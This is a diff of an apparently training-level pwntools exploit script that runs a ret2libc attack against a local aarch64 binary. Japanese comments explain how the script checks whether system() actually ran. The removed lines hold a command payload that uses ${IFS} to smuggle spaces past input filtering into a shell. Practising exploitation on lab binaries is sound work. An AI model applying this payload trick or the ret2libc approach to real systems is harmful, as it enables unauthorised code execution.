@@ -2,6 +2,8 @@
 
 from .common import *  # noqa: F401,F403
 
+from . import marker as stage_marker
+
 def run_level10() -> bool:
     """read() から libc を漏らして ret2libc。x86_64 版 Lv3 の「libc に落とす」に相当する。
 
@@ -13,11 +15,6 @@ def run_level10() -> bool:
     """
     elf = ELF("./hello_aarch64_read", checksec=False)
     libc = ELF(LIBC_PATH, checksec=False)
-    # 空白を ${IFS} にして 1 トークンで送る。シェルが動けば展開されて
-    # "PWNED_LIBC_AARCH64 OK" が出るが、動かない場合の echo は ${IFS} のままなので
-    # マーカー入りの文字列がそのまま現れない（echo による偽陽性を防ぐ）。
-    cmd = b"id;uname${IFS}-m;echo${IFS}PWNED_LIBC_AARCH64${IFS}OK"
-
     for attempt in range(1, 21):
         io = process("./hello_aarch64_read", stdout=PIPE)
 
@@ -67,8 +64,10 @@ def run_level10() -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-200:])
-        # 注意: コマンド文字列は vuln 側が echo するので、それを判定に使うと
-        # system が走っていなくても通ってしまう。id の出力（uid=）で判定する。
+        # 注意: 判定に台帳の marker（PWNED_LIBC_AARCH64_LV10）は使わない。コマンド文字列は
+        # vuln 側が echo するので、payload に marker の文字列が入っていると system が
+        # 走っていなくても現れてしまう。id の出力（uid=）で判定する。
+        # verify は台帳の marker を見るが、そちらは ${IFS} が展開された形なので echo では出ない。
         return "uid=" in out
     return False
 
